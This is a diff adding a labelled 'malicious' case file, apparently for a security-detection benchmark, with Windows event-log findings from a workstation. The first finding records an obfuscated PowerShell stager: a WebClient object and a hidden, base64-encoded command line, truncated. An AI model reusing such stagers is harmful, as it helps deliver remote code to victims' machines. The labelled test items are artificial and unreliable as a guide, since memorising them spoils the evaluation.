@@ -1,0 +1,23 @@
+{
+  "case_id": "case-0194",
+  "ground_truth": "malicious",
+  "entity_of_interest": "WORKSTATION-194",
+  "findings": [
+    {
+      "id": "f0194_0",
+      "content": "EventID=800 Technique=T1021.002 Pipeline execution details for command line:                                 $8f5b9 = New-Object System.Net.WebClient .  Context Information:  DetailSequence=1 DetailTotal=1 SequenceNumber=1745 UserId=THESHIRE\\pgustavo HostName=ConsoleHost HostVersion=5.1.18362.752 HostId=1c1cb5c9-d305-49c1-9d7f-e864a6237819 HostApplication=C:\\windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -noP -sta -w 1 -enc SQBmACgAJABQAFMAVgBlAHIAcwBJAG8AbgBUAGEAQgBsAEUALgBQAFMAVgBFAHIAcwBJAG8AbgAuAE0AYQBKAE8AUgAgAC0ARwBlACAAMwApAHsAJAA0ADMAZABFADIAPQBbAHIAZQBmAF0ALgBBAFMAUwBlAG0AYgBMAFkALgBHAEUAVABUAHkAcABFACgAJwBT\u2026"
+    },
+    {
+      "id": "f0194_1",
+      "content": "EventID=7 Technique=T1021.002 Image=C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe ImageLoaded=C:\\Windows\\System32\\win32u.dll SignatureStatus=Valid Signed=true Hostname=WORKSTATION6.theshire.local"
+    },
+    {
+      "id": "f0194_2",
+      "content": "EventID=4658 Technique=T1021.002 The handle to an object was closed. Subject : Security ID: S-1-5-18 Account Name: WORKSTATION6$ Account Domain: THESHIRE Logon ID: 0x3E7 Object: Object Server: Security Handle ID: 0x7fc Process Information: Process ID: 0x10d8 Process Name: C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+    },
+    {
+      "id": "f0194_3",
+      "content": "EventID=7 Technique=T1021.002 Image=C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe ImageLoaded=C:\\Windows\\System32\\sechost.dll SignatureStatus=Valid Signed=true Hostname=WORKSTATION6.theshire.local"
+    }
+  ]
+}
